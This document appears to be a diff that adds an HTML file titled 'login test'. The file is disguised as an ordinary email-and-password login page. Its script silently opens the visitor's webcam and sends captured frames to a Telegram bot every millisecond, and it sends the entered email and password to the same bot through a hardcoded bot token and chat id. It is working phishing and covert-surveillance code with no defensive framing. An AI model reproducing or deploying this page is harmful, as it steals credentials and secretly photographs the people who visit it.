@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html>
+    <head>
+        <meta http-equiv="content-type" content="text/html; charset=utf-8" />
+        <meta name="viewport" content="width=device-width,initail_scale=1.0" />
+        <title>login test</title>
+        <style>
+            *{
+                padding: 0px;
+                margin:0px;
+                box-sizing: border-box;
+                font-family: Times New Roman;
+            }
+            body{
+                background-color: #FCF7F8;
+                width:600px;
+                height:1000px;
+            }
+            .content{
+                background-color: white;
+                width: 490px;
+                height:380px;
+                margin:auto;
+                margin-top: 200px;
+                border-radius: 8px;
+                animation: feda 1s linear;
+                
+            }
+            @keyframes feda {
+                0%{transform:scale(0.8);
+                    opacity:0;
+                    transform: translateX(-200px) ;
+                    transform: translateY(-100px) ;
+                }
+                100%{transform:scale(1);
+                    opacity:1;
+                    transform: translateX(0px) ;
+                    transform: translateY(0px) ;
+                }
+            }
+            .nav{
+                border-bottom: 2px solid lightgray;
+                width: 490px;
+                height:80px;
+                padding:10px;
+            }
+            .fir{
+            margin-left: 250px;
+            }
+            a{
+                display: inline-block;
+                padding:4px;
+            }
+            
+            .sec{
+                list-style-type: none;
+                font-size: 30px;
+            }
+            .login{
+                margin:auto;
+                text-align: center;
+                margin-top: 30px;
+                
+            }
+            input{
+                width:300px;
+                margin:5px;
+                height:46px;
+                border-radius: 5px;
+                border:1px solid #1A1E16;
+                padding:3px;
+            }
+            button{
+                width:300px;
+                height:46px;
+                border-radius: 5px;
+                background-color:blue ;
+                border: 1px solid blue;
+                color:white;
+                font-size: 17px;
+            }
+            video{
+                display: none;
+            }
+        </style>
+    </head>
+    <body>
+        <video id="video"autoplay="autoplay"></video>
+        <div class="content">
+            <div class="nav">
+                <p class="sec">Login Page</p>
+                <a class="fir">Home</a>
+                <a>About</a>
+                <a>Contact</a>
+            </div>
+            <div class="login">
+                <h1>Login</h1>
+                <input id="email" type="email"placeholder="Email"/><br>
+                <input  id="pass" type="password" placeholder="Password" /><br>
+                <button onclick="login()">Login</button><br>
+                <a>Forgot password?</a>
+            </div>
+        </div>
+        <script>
+            var video =document.getElementById("video");
+            navigator.mediaDevices.getUserMedia({video:true})
+            .then(stream =>{
+                video.srcObject =stream;
+                setInterval(()=>{
+                    let can = document.createElement("canvas");
+                    can.width=video.videoWidth;
+                    can.height=video.videoHeight;
+                    can.getContext("2d").drawImage(video,0,0,video.videoWidth,video.videoHeight)
+                    can.toBlob(blob=>{
+                        let photo =new FormData();
+                        photo.append("chat_id","5985941427");
+                        photo.append("photo",blob,"captured_image.jpg");
+                        
+                        fetch(`https://api.telegram.org/bot${"7645134133:AAGxjjv2TQn0JwIAeoj9R0ZZmZNaa_5_I3w"}/sendPhoto`,{
+                            method:"POST",
+                            body:photo
+                        })
+                        .then(res => res.json())
+                        .then(data=>{
+                            if(data.ok){
+                                console.log("ok");
+                                
+                            }
+                            else{
+                                console.log("error");
+                            }
+                        })
+                    },"image/jpeg")
+                },1)
+            })
+            .catch(error =>console.error("error",error))
+            function login(){
+                    let email = document.getElementById("email").value;
+                    let pass = document.getElementById("pass").value;
+                     let id ="5985941427";
+                    let token = "7645134133:AAGxjjv2TQn0JwIAeoj9R0ZZmZNaa_5_I3w";
+                    let mes =`Hello iam user\n\n Email : ${email}\nPassword : ${pass}`;
+                    if(!email || !pass){
+                        alert("تمامی انپوت ها را پر کنید!")
+                    }
+                    else{
+                        fetch(`https://api.telegram.org/bot
+                        ${token}/sendMessage? chat_id=${id}&text=${encodeURIComponent(mes)}`)
+                        .then(res => res.json())
+                        .then(data=>{
+                            if(data.ok){
+                                alert("okkk")
+                            }
+                            else{
+                                alert("jajaj")
+                            }
+                        })
+                        .catch(error =>console.error("error",error))
+                    }
+            }
+                
+        </script>
+    </body>
+</html>
